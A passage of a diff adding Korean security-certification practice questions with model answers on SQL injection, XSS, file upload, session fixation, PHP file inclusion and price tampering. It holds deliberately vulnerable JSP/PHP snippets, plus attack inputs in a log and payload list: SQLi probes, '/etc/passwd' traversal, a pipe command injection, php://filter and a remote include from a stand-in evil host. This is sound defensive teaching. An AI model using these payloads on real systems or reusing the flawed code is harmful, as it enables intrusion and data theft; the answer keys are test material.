+    <p><span class="ans-key">모범답안</span> 위험: ① DBMS 종류와 입력이 SQL 문장에 결합된다는 사실이 드러나 SQL 인젝션의 근거와 공격 문법을 제공한다. ② 내부 클래스 구조와 사용 기술(Spring 등), WAS(Web Application Server) 제품·버전이 드러나 알려진 취약점(Vulnerability)을 골라 공격할 수 있다. 조치: web.xml에 <code>&lt;error-page&gt;</code>로 404·500 상태 코드(Status Code)와 <code>java.lang.Throwable</code> 예외를 공통 오류 화면으로 지정한다. php.ini에서 <code>display_errors = Off</code>, <code>log_errors = On</code>(오류는 서버 로그에만), 필요하면 <code>expose_php = Off</code>.</p>
+    <p>채점 기준(12점): 위험 두 가지 각 3점, 설정 각 3점(web.xml은 error-page, PHP는 display_errors=Off가 있어야 만점).</p>
+    <p>해설: 오류 숨김은 정보 누출(Information Leakage) 대책이지 SQL 인젝션 대책이 아니다. 블라인드 기법은 오류 없이도 동작한다. 스택 트레이스(Stack Trace)는 서버 로그에만 남긴다(개념편 12절).</p>
+  </details>
+</section>
+
+<section class="q" id="q32">
+  <div class="q-head"><span class="q-no">32</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">대응 판정</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">웹 진단 결과 "상품 검색 기능의 SQL 인젝션"과 "주문 상세 화면의 IDOR(주문 번호만 바꾸면 남의 주문이 보임)"가 나왔다. 개발팀이 아래 다섯 가지 조치 계획을 올렸다. 각 조치가 어느 취약점의 근본 대책인지 보완 대책인지 판정하고, ㉤만으로는 두 취약점 어느 쪽의 근본 대책도 되지 못하는 이유를 쓰시오.</p>
+  <div class="q-box">
+  <p>㉠ 웹 방화벽(WAF)에 SQL 인젝션 탐지 규칙을 추가한다.</p>
+  <p>㉡ 검색 질의를 Prepared Statement로 바꾼다.</p>
+  <p>㉢ 주문을 조회할 때 그 주문의 회원 번호가 세션의 로그인 사용자와 같은지 서버에서 확인한다.</p>
+  <p>㉣ 웹 애플리케이션이 쓰는 DB 계정에서 테이블 삭제·관리자 권한을 회수한다.</p>
+  <p>㉤ 서버에서 주문 번호는 숫자 열 자리만, 검색어는 50자 이하만 받도록 허용 목록으로 검증한다.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>㉠ SQL 인젝션의 보완 대책. 알려진 공격 문자열을 걸러 시간을 벌 뿐이고, 표기를 바꾼 공격은 통과할 수 있다.</li>
+    <li>㉡ SQL 인젝션의 근본 대책(구조 분리). 질의 구조를 먼저 확정하고 입력은 값으로만 묶으므로 입력이 문법이 되지 못한다.</li>
+    <li>㉢ IDOR의 근본 대책(권한 확인). 요청마다 서버가 자원의 소유자를 확인한다.</li>
+    <li>㉣ SQL 인젝션의 보완 대책(최소 권한). 공격을 막지 못하고, 뚫렸을 때의 피해를 줄인다.</li>
+    <li>㉤ 두 취약점 모두의 보완 대책(입력 검증[Input Validation]).</li>
+    <li>이유: ① 검색어는 업무상 작은따옴표 같은 문자(예: <code>Rock'n'Roll</code>)도 받아야 하므로 길이·문자 검증으로 SQL 문법이 될 문자를 모두 막을 수 없다. 입력 시점에는 그 값이 SQL·HTML·셸 가운데 어느 싱크로 갈지 모르므로 모든 싱크에 안전한 검증 규칙을 만들 수 없고, 안전성은 싱크 쪽의 구조 분리가 보장한다. ② IDOR에서 남의 주문 번호도 형식상 올바른 숫자 열 자리이므로 형식 검증을 그대로 통과한다. 필요한 것은 값의 모양이 아니라 "이 사용자의 주문인가"라는 소유자 확인이다.</li>
+    </ul>
+    <p>채점 기준(12점): 다섯 조치의 판정 각 1.5점(대상 취약점과 근본·보완 구분이 모두 맞아야, 7.5점), 이유 4.5점(① 싱크를 모르고 허용할 문자가 특수문자가 됨 2.5점, ② 형식이 맞는 남의 번호는 통과함 2점). ㉠을 근본 대책으로 쓰면 그 항목 0점.</p>
+    <p>해설: 개념편 13절의 다섯 원리로 정리하면 근본 대책은 구조 분리(인젝션 계열)와 권한 확인(CSRF·파라미터 변조·IDOR) 두 가지이고, 입력 검증·최소 권한·웹 방화벽은 보완책이다. 입력 검증은 주문 번호처럼 형식이 분명한 값을 엄격히 거르는 데는 쓸모가 있으므로 빼라는 뜻이 아니다. 근본 대책 위에 덧붙이는 것이다. 서술형에서 "대응 방안"을 물으면 근본 대책 하나를 먼저 쓰고 보완 대책을 덧붙인다(개념편 13절, 그림 K11-20과 심화).</p>
+  </details>
+</section>
+
+<!-- ====================================================== 실무형 -->
+<h2 id="practice">실무형</h2>
+
+<section class="q" id="q33">
+  <div class="q-head"><span class="q-no">33</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">로그 분석</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">다음은 웹 서버 접근 로그의 일부다(앞의 번호는 설명용). 물음에 답하시오.</p>
+  <pre><code>1 203.0.113.7 - - [08/Dec/2026:10:15:01 +0900] "GET /notice/view?no=21 HTTP/1.1" 200 7032 "-" "Mozilla/5.0"
+2 203.0.113.7 - - [08/Dec/2026:10:15:09 +0900] "GET /notice/view?no=21%27 HTTP/1.1" 500 1377 "-" "Mozilla/5.0"
+3 203.0.113.7 - - [08/Dec/2026:10:15:20 +0900] "GET /notice/view?no=21%20AND%201%3D2 HTTP/1.1" 200 2145 "-" "Mozilla/5.0"
+4 203.0.113.7 - - [08/Dec/2026:10:16:02 +0900] "GET /download.jsp?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1" 200 2381 "-" "Mozilla/5.0"
+5 203.0.113.7 - - [08/Dec/2026:10:16:40 +0900] "GET /search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E HTTP/1.1" 200 4410 "-" "Mozilla/5.0"
+6 203.0.113.7 - - [08/Dec/2026:10:17:02 +0900] "GET /tools/ping.php?ip=127.0.0.1 HTTP/1.1" 200 540 "-" "Mozilla/5.0"
+7 203.0.113.7 - - [08/Dec/2026:10:17:15 +0900] "GET /tools/ping.php?ip=127.0.0.1%7Cid HTTP/1.1" 200 338 "-" "Mozilla/5.0"</code></pre>
+  <div class="q-box">
+  <p>(1) 2·3·4·5·7행의 요청 값을 URL 디코딩하고, 각각 어떤 공격 시도인지 쓰시오.</p>
+  <p>(2) 1~3행의 상태 코드와 응답 크기로 판단할 수 있는 것을 쓰시오.</p>
+  <p>(3) 5행만으로는 공격 성공 여부를 판단할 수 없는 이유와, 확인하려면 무엇을 봐야 하는지 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <figure class="fig">
+    <svg viewBox="0 0 720 230" role="img" xmlns="http://www.w3.org/2000/svg"><title>접근 로그 줄별 디코딩과 판정</title>
+    <rect x="10" y="10" width="700" height="30" rx="4" class="bx"/>
+    <text x="24" y="30" class="t-b">행</text><text x="70" y="30" class="t-b">디코딩한 입력</text><text x="420" y="30" class="t-b">공격 시도</text><text x="590" y="30" class="t-b">로그로 본 결과</text>
+    <rect x="10" y="46" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="66">2</text><text x="70" y="66" class="t-m">no=21'</text><text x="420" y="66">SQL 인젝션</text><text x="590" y="66" class="t-s">500: 문법 깨짐</text>
+    <rect x="10" y="82" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="102">3</text><text x="70" y="102" class="t-m">no=21 AND 1=2</text><text x="420" y="102">SQL 인젝션</text><text x="590" y="102" class="t-s">크기 차이: 조건 평가</text>
+    <rect x="10" y="118" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="138">4</text><text x="70" y="138" class="t-m">file=../../../../etc/passwd</text><text x="420" y="138">경로 조작</text><text x="590" y="138" class="t-s">200: 성공 의심</text>
+    <rect x="10" y="154" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="174">5</text><text x="70" y="174" class="t-m">q=&lt;script&gt;alert(1)&lt;/script&gt;</text><text x="420" y="174">반사형 XSS</text><text x="590" y="174" class="t-s">응답 본문 확인 필요</text>
+    <rect x="10" y="190" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="210">7</text><text x="70" y="210" class="t-m">ip=127.0.0.1|id</text><text x="420" y="210">OS 명령 실행</text><text x="590" y="210" class="t-s">6행보다 작음</text>
+    </svg>
+    <figcaption><b>그림 K11-P1</b> 33번의 줄별 판정. <code>%27</code>=작은따옴표, <code>%20</code>=공백, <code>%3D</code>=등호, <code>%2F</code>=슬래시, <code>%3C</code>·<code>%3E</code>=꺾쇠, <code>%7C</code>=파이프.</figcaption>
+    </figure>
+    <ul>
+    <li>(1) 그림 K11-P1과 같다. 7행의 <code>|</code>는 앞 명령의 출력을 뒤 명령의 입력으로 넘기는 파이프다. <code>id</code>는 입력을 읽지 않으므로 ping의 출력은 화면에 나오지 않고 <code>id</code>의 출력 한 줄만 응답에 나온다. 그래서 7행 응답(338바이트)이 정상 ping 결과를 담은 6행(540바이트)보다 작다. <code>;</code>를 썼다면 ping 결과 뒤에 <code>id</code> 결과가 덧붙어 6행보다 커졌을 것이다.</li>
+    <li>(2) 1행(정상) 7,032바이트, 3행(<code>AND 1=2</code>) 2,145바이트로 크기가 달라졌다. 입력한 조건이 SQL 질의에서 평가되었다는 뜻이므로 SQL 인젝션 취약 가능성이 높다. 2행의 500은 따옴표가 SQL 문법을 깨뜨렸다는 보조 근거다.</li>
+    <li>(3) 접근 로그에는 요청과 상태 코드·크기만 남고 응답 본문은 남지 않는다. XSS 성공은 응답 본문에 <code>&lt;script&gt;</code>가 인코딩 없이 나왔는지로 판단하므로, 같은 요청을 재현해 응답 본문을 보거나(또는 WAF·애플리케이션 로그) 출력 코드를 확인해야 한다. 200은 페이지가 정상 응답했다는 뜻일 뿐이다.</li>
+    </ul>
+    <p>채점 기준(16점): (1) 다섯 줄 각 1.5점(디코딩과 공격 이름이 모두 맞아야) 7.5점 (2) 크기 차이 → 조건 평가 → SQL 인젝션 3.5점 (3) 본문이 로그에 없음 2.5점 + 확인 방법 2.5점.</p>
+    <p>해설: 로그는 Combined 로그 형식(Combined Log Format)이다. 상태 코드 다음 숫자가 응답 크기, 그 뒤 두 개가 Referer와 User-Agent다(개념편 2절의 로그 판독). 2행의 500 응답이 1,377바이트로 작은 것은 공통 오류 화면이나 오류 문구만 내려갔기 때문이다. 4행의 200도 확정 근거는 아니다(파일이 없을 때도 200과 안내 화면을 주는 서버가 있다). 정상 다운로드 오류 응답의 크기와 비교하거나 재현해 본문을 확인한다. 웹 로그 분석 전반은 <a href="../concepts/k12-web-server-sec.html">K12</a>에서 다룬다.</p>
+  </details>
+</section>
+
+<section class="q" id="q34">
+  <div class="q-head"><span class="q-no">34</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">코드 진단</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">다음 JSP 게시글 보기 페이지에서 취약점 세 가지를 찾아 줄 번호와 이름을 쓰고, 고친 코드를 제시하시오.</p>
+  <pre><code> 1  &lt;%@ page contentType="text/html; charset=UTF-8" %&gt;
+ 2  &lt;%
+ 3    String no = request.getParameter("no");
+ 4    Statement st = conn.createStatement();
+ 5    ResultSet rs = st.executeQuery("SELECT title, content FROM board WHERE no = " + no);
+ 6    rs.next();
+ 7  %&gt;
+ 8  &lt;h2&gt;&lt;%= rs.getString("title") %&gt;&lt;/h2&gt;
+ 9  &lt;div&gt;&lt;%= rs.getString("content") %&gt;&lt;/div&gt;
+10  &lt;a href="list.jsp?page=&lt;%= request.getParameter("page") %&gt;"&gt;목록&lt;/a&gt;</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>3~5행: SQL 인젝션. <code>no</code>가 검증 없이 SQL 문자열에 결합되어 <code>Statement</code>로 실행된다. 숫자형이라 따옴표 없이 <code>no=1 OR 1=1</code>이 조건이 된다.</li>
+    <li>8~9행: 저장형 XSS(Stored XSS). DB에 저장된 제목·본문(다른 사용자가 등록한 값)이 인코딩 없이 출력된다.</li>
+    <li>10행: 반사형 XSS. 요청의 <code>page</code> 값이 <code>href</code> 속성 안에 인코딩 없이 반사되어, 큰따옴표로 속성을 닫고 이벤트 처리기를 덧붙일 수 있다.</li>
+    </ul>
+    <pre><code>&lt;%@ taglib prefix="c" uri="http://java.sun.com/jsp/jstl/core" %&gt;
+&lt;%
+  int no = Integer.parseInt(request.getParameter("no"));          // 숫자 검증
+  PreparedStatement ps = conn.prepareStatement(
+      "SELECT title, content FROM board WHERE no = ?");
+  ps.setInt(1, no);
+  ResultSet rs = ps.executeQuery();
+  if (!rs.next()) { response.sendError(404); return; }
+  pageContext.setAttribute("title", rs.getString("title"));
+  pageContext.setAttribute("content", rs.getString("content"));
+  String pg = request.getParameter("page");
+  pageContext.setAttribute("pg", (pg != null &amp;&amp; pg.matches("\\d{1,4}")) ? pg : "1");
+%&gt;
+&lt;h2&gt;&lt;c:out value="${title}"/&gt;&lt;/h2&gt;
+&lt;div&gt;&lt;c:out value="${content}"/&gt;&lt;/div&gt;
+&lt;a href="list.jsp?page=${pg}"&gt;목록&lt;/a&gt;</code></pre>
+    <p>채점 기준(16점): 취약점 세 개 각 2.5점(줄 번호와 이름이 모두 맞아야), 고친 코드 8.5점(Prepared Statement 3, 제목·본문 출력 인코딩 3, page 검증 또는 인코딩 2.5). 8~9행과 10행을 "XSS" 하나로 묶어 쓰면 5점 중 2.5점. 줄 번호 인정 범위: SQL 인젝션은 싱크 줄이 들어 있으면 만점이다(5행만, 3·5행, 3~5행 모두 인정, 3행만 쓰면 1.5점). 저장형 XSS는 8·9행을 모두 적어야 만점이고 한 줄만 쓰면 1.5점이다.</p>
+    <p>해설: 게시판 본문이 HTML 서식을 허용해야 한다면 전부 인코딩할 수 없으므로 허용 태그만 남기는 HTML 새니타이저(Sanitizer)를 쓴다. 10행처럼 숫자만 와야 하는 값은 형식 검증이 출력 인코딩보다 간단하고 확실하다. 마지막 줄의 <code>${pg}</code>는 숫자만 남긴 값이라 인코딩 없이 써도 된다. <code>rs.next()</code>의 결과를 확인하지 않으면 없는 글 번호에서 예외와 함께 스택 트레이스가 노출될 수 있으므로 404 처리도 함께 넣었다.</p>
+  </details>
+</section>
+
+<section class="q" id="q35">
+  <div class="q-head"><span class="q-no">35</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">파일 업로드</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">다음은 업로드 처리 코드와 진단 결과다. 물음에 답하시오.</p>
+  <pre><code> 1  Part part = request.getPart("file");
+ 2  if (!part.getContentType().startsWith("image/")) { response.sendError(400); return; }
+ 3  String name = part.getSubmittedFileName();
+ 4  part.write(getServletContext().getRealPath("/upload/") + name);
+
+[업로드 요청의 파일 부분]
+Content-Disposition: form-data; name="file"; filename="cmd.jsp"
+Content-Type: image/png
+
+[결과] GET /upload/cmd.jsp → 200, 시험 문자열 upload-test-7731 출력</code></pre>
+  <div class="q-box">
+  <p>(1) 2행의 검사가 통과된 이유를 쓰시오.</p>
+  <p>(2) 3~4행에서 웹셸 실행을 가능하게 만든 문제를 두 가지 쓰시오.</p>
+  <p>(3) 조치 방법을 네 가지 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>(1) <code>getContentType()</code>은 요청의 각 부분에 클라이언트가 적어 보낸 <code>Content-Type</code> 헤더 값이다. 공격자가 <code>image/png</code>라고 적으면 내용이 JSP여도 통과한다.</li>
+    <li>(2) ① 클라이언트가 보낸 파일 이름(<code>cmd.jsp</code>)과 확장자를 그대로 저장 이름으로 썼다. ② 저장 위치가 웹 애플리케이션의 <code>/upload/</code>, 곧 웹 루트 안이어서 URL로 요청하면 WAS가 JSP로 실행한다. (보너스: 이름에 <code>../</code>가 들어 있으면 다른 디렉터리에도 쓸 수 있다.)</li>
+    <li>(3) 서버 측 확장자 허용 목록 검증(마지막 확장자, 소문자 변환), 웹 루트 밖 저장, 저장 이름은 서버가 난수로 생성하고 원래 이름은 DB에 기록, 업로드 디렉터리 실행 권한 제거, 파일 크기 제한, 내용 검사(이미지 재인코딩), 다운로드는 권한 확인 후 <code>Content-Disposition: attachment</code>로 전송 가운데 네 가지.</li>
+    </ul>
+    <p>채점 기준(16점): (1) 3점("클라이언트가 정한 값"이 핵심) (2) 각 3점 (3) 한 가지당 1.75점(네 가지, 7점). (3)에 "Content-Type 검사 강화", "클라이언트 스크립트로 확장자 검사"는 0점.</p>
+    <p>해설: 업로드 취약점의 두 성립 조건(실행 파일이 올라감, URL로 실행됨)을 모두 열어 둔 코드다. 2행을 확장자 허용 목록으로 바꾸는 것만으로는 대체 확장자·이중 확장자 위험이 남으므로, 저장 위치와 저장 이름을 바꿔 두 번째 조건을 끊는 것이 핵심이다(개념편 7절).</p>
+  </details>
+</section>
+
+<section class="q" id="q36">
+  <div class="q-head"><span class="q-no">36</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">세션</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">다음은 한 웹 서비스의 세션 진단 기록이다. 취약점을 세 가지 이상 찾아 근거와 함께 쓰고, 각각의 조치를 쓰시오.</p>
+  <pre><code>① 로그인 전 첫 응답
+   Set-Cookie: JSESSIONID=7A31C0D95E2B48F1A6C3D07E9B25F418; Path=/
+② 로그인 성공 응답(POST /login.do)
+   HTTP/1.1 302 Found
+   Location: /mypage.do;jsessionid=7A31C0D95E2B48F1A6C3D07E9B25F418
+   (Set-Cookie 헤더 없음)
+③ 로그아웃(GET /logout.do) 뒤, 복사해 둔 7A31C0D9… 값을 쿠키에 넣어 /mypage.do 요청
+   HTTP/1.1 200 OK  … 홍길동님의 회원 정보 …</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <div class="tbl-wrap">
+    <table>
+    <thead><tr><th>취약점</th><th>근거</th><th>조치</th></tr></thead>
+    <tbody>
+    <tr><td>세션 고정</td><td>①과 ②의 세션 ID가 같다. 로그인 시 재발급하지 않았다</td><td>인증 성공 시 기존 세션 <code>invalidate()</code> 후 새 세션 생성(또는 <code>changeSessionId()</code>)</td></tr>
+    <tr><td>쿠키 보호 속성 누락</td><td>①의 Set-Cookie에 Secure·HttpOnly(·SameSite)가 없다</td><td>web.xml <code>cookie-config</code>에 <code>http-only</code>, <code>secure</code> true. SameSite는 web.xml 전용 항목이 없으므로 컨테이너 설정(톰캣 <code>CookieProcessor</code>의 <code>sameSiteCookies</code>)이나 응답 필터로 붙인다</td></tr>
+    <tr><td>URL로 세션 ID 노출</td><td>②의 Location에 <code>;jsessionid=</code>가 붙었다. Referer·로그·북마크로 샌다</td><td><code>&lt;tracking-mode&gt;COOKIE&lt;/tracking-mode&gt;</code>로 URL 재작성 금지</td></tr>
+    <tr><td>불충분한 세션 만료</td><td>③ 로그아웃 뒤에도 옛 ID로 회원 정보가 보인다. 서버 세션이 살아 있다</td><td>로그아웃 시 <code>session.invalidate()</code>로 서버 세션 폐기, 유휴 만료(<code>session-timeout</code>) 설정</td></tr>
+    </tbody>
+    </table>
+    </div>
+    <p>채점 기준(16점): 취약점 하나당 근거 2.5점 + 조치 2.5점, 최대 세 개(15점). 세 개를 모두 맞게 쓰면 1점을 더해 총 16점(네 개를 모두 맞게 써도 16점).</p>
+    <p>참고: 표의 이름은 일반 용어다. 2026판 기반시설 가이드의 항목명으로는 넷 모두 "불충분한 세션 관리"(세션 ID가 평문 HTTP로 오가는 문제까지 보면 "데이터 평문 전송"도 함께)에 해당한다.</p>
+    <p>해설: 세 가지 문제가 겹치면 공격자는 자기가 받은 세션 ID를 URL에 넣어 피해자에게 보내고(세션 고정), 피해자가 로그인한 뒤 그 ID로 접속하며, 피해자가 로그아웃해도 계속 쓸 수 있다. 세션 하이재킹(Session Hijacking)과 달리 ID를 훔칠 필요가 없다는 점이 세션 고정의 특징이다(개념편 11절).</p>
+  </details>
+</section>
+
+<section class="q" id="q37">
+  <div class="q-head"><span class="q-no">37</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">파일 삽입</span><span class="tag">난이도 상</span></div>
+  <p class="q-body">다음 PHP 코드와 서버의 php.ini 설정을 보고, 세 요청이 각각 성공하는지 판단해 이유를 쓰고, 조치 방법(코드와 설정)을 쓰시오.</p>
+  <pre><code>&lt;?php
+  $page = $_GET['page'] ?? 'home.php';
+  include($page);
+?&gt;
+
+; php.ini (현재 값)
+allow_url_fopen   = On
+allow_url_include = Off
+; open_basedir 지정 없음
+
+(가) GET /index.php?page=../../../../etc/passwd
+(나) GET /index.php?page=php://filter/convert.base64-encode/resource=config.php
+(다) GET /index.php?page=http://evil.example.net/t.txt</code></pre>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>(가) 성공. 서버 안의 파일을 포함하는 LFI이며, <code>open_basedir</code>가 없어 디렉터리 밖 파일도 열린다. PHP 코드가 아닌 파일은 내용이 그대로 출력된다.</li>
+    <li>(나) 성공. <code>php://filter</code>에 대한 <code>allow_url_include</code> 제한은 감싼 대상을 따르는데, 여기서 감싼 대상(<code>resource=config.php</code>)은 서버 안의 로컬 파일이므로 <code>allow_url_include</code>가 Off여도 쓸 수 있다. <code>config.php</code>를 실행하지 않고 소스를 Base64로 출력하므로 DB 계정 등이 노출된다.</li>
+    <li>(다) 실패. 외부 URL을 include하는 RFI는 <code>allow_url_include = On</code>일 때만 성립한다. <code>allow_url_fopen = On</code>만으로는 include 계열의 원격 포함이 허용되지 않는다.</li>
+    <li>조치(코드): 입력을 파일 이름으로 쓰지 않고 키로만 쓴다. 예) <code>$pages = ['home'=&gt;'home.php','notice'=&gt;'notice.php']; include __DIR__.'/pages/'.($pages[$_GET['page'] ?? 'home'] ?? 'home.php');</code></li>
+    <li>조치(설정): <code>allow_url_include = Off</code> 유지, 원격 열기가 필요 없으면 <code>allow_url_fopen = Off</code>, <code>open_basedir</code>로 열 수 있는 디렉터리를 애플리케이션 경로로 제한.</li>
+    </ul>
+    <p>채점 기준(16점): (가)(나)(다) 판정과 이유 각 3점(판정만 맞으면 1.5점), 코드 조치 3.5점(허용 목록 방식이어야 만점, <code>../</code> 제거 필터만이면 1점), 설정 조치 3.5점.</p>
+    <p>해설: 파일 포함(File Inclusion)은 포함한 파일의 PHP 코드를 실행한다는 점에서 경로 조작과 다르다. 그래서 (가)·(나)처럼 읽기에 그치는 것 말고도, 업로드한 이미지 속에 숨긴 코드나 로그 파일에 기록된 코드를 포함시키면 코드 실행으로 이어진다. <code>open_basedir</code>는 피해 범위를 줄이는 보완책이고, 근본 대책은 포함 대상 허용 목록이다(개념편 9절, 그림 K11-15).</p>
+  </details>
+</section>
+
+<section class="q" id="q38">
+  <div class="q-head"><span class="q-no">38</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">요청·코드 진단</span><span class="tag">난이도 중</span></div>
+  <p class="q-body">다음은 주문 결제 기능의 진단 기록과 서버 코드다. 물음에 답하시오.</p>
+  <pre><code>① 정상 요청(화면에서 수량 2 선택, 10% 쿠폰 적용)
+   POST /order/checkout.do
+   itemNo=3307&amp;qty=2&amp;unitPrice=45000&amp;couponRate=10     →  결제 금액 81,000원
+② 웹 프록시에서 값을 고쳐 보낸 요청
+   itemNo=3307&amp;qty=2&amp;unitPrice=450&amp;couponRate=10       →  결제 금액 810원, 주문 완료
+③ 웹 프록시에서 값을 고쳐 보낸 요청
+   itemNo=3307&amp;qty=-3&amp;unitPrice=45000&amp;couponRate=10    →  결제 금액 -121,500원, 포인트로 적립
+
+[서버 코드]
+ 1  int qty    = Integer.parseInt(request.getParameter("qty"));
+ 2  int price  = Integer.parseInt(request.getParameter("unitPrice"));
+ 3  int rate   = Integer.parseInt(request.getParameter("couponRate"));
+ 4  int amount = price * qty * (100 - rate) / 100;
+ 5  payment.charge(loginUser, amount);</code></pre>
+  <div class="q-box">
+  <p>(1) ②·③에서 드러난 취약점의 이름과 판단 근거를 쓰시오.</p>
+  <p>(2) 서버 코드에서 클라이언트가 보낸 값을 그대로 믿은 줄을 세 개 찾아, 각 줄이 허용하는 공격을 쓰시오.</p>
+  <p>(3) 1~5행을 고친 코드(또는 고칠 내용)를 쓰시오.</p>
+  </div>
+  <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+  <details class="ans"><summary>모범답안과 해설</summary>
+    <p><span class="ans-key">모범답안</span></p>
+    <ul>
+    <li>(1) 파라미터 변조(가격·수량 변조). 근거: 화면에서 고를 수 없는 단가(450)와 음수 수량(-3)을 요청 단계에서 바꿔 보냈는데, 서버가 그 값대로 금액을 계산해 결제·적립까지 처리했다.</li>
+    <li>(2) 2행: 단가를 요청 값으로 받아 단가를 마음대로 낮출 수 있다(②). 1행: 수량의 범위를 확인하지 않아 음수 수량으로 음수 금액, 곧 포인트 적립이 생긴다(③). 3행: 할인율을 요청 값으로 받아 <code>couponRate=100</code>이면 0원 결제, 쿠폰이 없는 사용자도 할인을 받는다.</li>
+    <li>(3) 아래 코드처럼 단가는 상품 DB에서, 할인율은 그 사용자에게 발급된 쿠폰을 서버에서 조회해 정하고, 수량은 범위를 검증한다.</li>
+    </ul>
+    <pre><code>Item item = itemDao.find(Integer.parseInt(request.getParameter("itemNo")));
+int qty = Integer.parseInt(request.getParameter("qty"));
+if (item == null || qty &lt; 1 || qty &gt; 100) { response.sendError(400); return; }
+Coupon c = couponDao.findUsable(loginUser, request.getParameter("couponId")); // 소유·사용 여부 확인
+int rate = (c == null) ? 0 : c.getRate();
+int amount = item.getPrice() * qty * (100 - rate) / 100;
+payment.charge(loginUser, amount);</code></pre>
+    <p>채점 기준(16점): (1) 이름 2점 + 근거 2점("클라이언트 값을 서버가 검증 없이 사용"이 핵심) (2) 줄마다 2점(줄 번호와 공격이 모두 맞아야, 세 줄 6점) (3) 단가를 DB에서 다시 가져옴 2점, 수량 범위 검증 2점, 할인율을 서버의 쿠폰 정보로 정함 2점(6점).</p>
+    <p>인정 답안: (1) "가격 변조", "파라미터 조작", 보안약점 항목명 "보안기능 결정에 사용되는 부적절한 입력값". (3)에 "숨은 필드를 읽기 전용으로 바꾼다", "자바스크립트로 금액 검증"은 0점(화면의 모양일 뿐 요청은 그대로 고쳐진다). "금액을 서명·암호화(Encryption)해 보낸다"는 보완책으로 1점.</p>
+    <p>해설: 판정의 핵심은 "결제 금액을 정하는 값이 어디서 오는가"다. 단가·할인율처럼 서버가 이미 아는 값은 요청에서 받지 않고, 사용자가 정해야 하는 값(상품 번호, 수량, 사용할 쿠폰)만 받아 서버가 범위와 소유를 확인한다. 4행의 계산식은 그대로 두어도 되지만, 들어가는 값의 출처를 바꿔야 한다(개념편 10절의 유형 표와 고친 코드).</p>
+  </details>
+</section>
+
+<!-- ====================================================== 정답표 -->
+<h2 id="answers">빠른 정답표</h2>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th class="c">번호</th><th>유형</th><th>정답·핵심</th></tr></thead>
+<tbody>
+<tr><td class="c"><a href="#q01">01</a></td><td>단답</td><td>㉠ 1, 2, 3 ㉡ 싱크(Sink) ㉢ 오염 분석(Taint Analysis)</td></tr>
+<tr><td class="c"><a href="#q02">02</a></td><td>단답</td><td>㉠ SQL 인젝션 ㉡ 블라인드(불리언 기반) SQL 인젝션</td></tr>
+<tr><td class="c"><a href="#q03">03</a></td><td>단답</td><td><code>${userId}</code> → <code>#{userId}</code></td></tr>
+<tr><td class="c"><a href="#q04">04</a></td><td>단답</td><td>㉠ prepareStatement ㉡ ?</td></tr>
+<tr><td class="c"><a href="#q05">05</a></td><td>단답</td><td>㉠ <code>AND user_pw = '1234'</code> ㉡ 3 ㉢ UNION 기반 SQL 인젝션</td></tr>
+<tr><td class="c"><a href="#q06">06</a></td><td>단답</td><td>㉠ 1 ㉡ 반사형 XSS</td></tr>
+<tr><td class="c"><a href="#q07">07</a></td><td>단답</td><td>㉠ DOM 기반 XSS ㉡ textContent</td></tr>
+<tr><td class="c"><a href="#q08">08</a></td><td>단답</td><td>ENT_QUOTES</td></tr>
+<tr><td class="c"><a href="#q09">09</a></td><td>단답</td><td>㉠ Secure ㉡ HttpOnly</td></tr>
+<tr><td class="c"><a href="#q10">10</a></td><td>단답</td><td>㉠ CSRF ㉡ CSRF 토큰 검증</td></tr>
+<tr><td class="c"><a href="#q11">11</a></td><td>단답</td><td>Strict</td></tr>
+<tr><td class="c"><a href="#q12">12</a></td><td>단답</td><td>SSRF</td></tr>
+<tr><td class="c"><a href="#q13">13</a></td><td>단답</td><td>192.168.10.20</td></tr>
+<tr><td class="c"><a href="#q14">14</a></td><td>단답</td><td>㉠ OS 명령 실행(명령 삽입) ㉡ 줄바꿈(LF)</td></tr>
+<tr><td class="c"><a href="#q15">15</a></td><td>단답</td><td>escapeshellarg</td></tr>
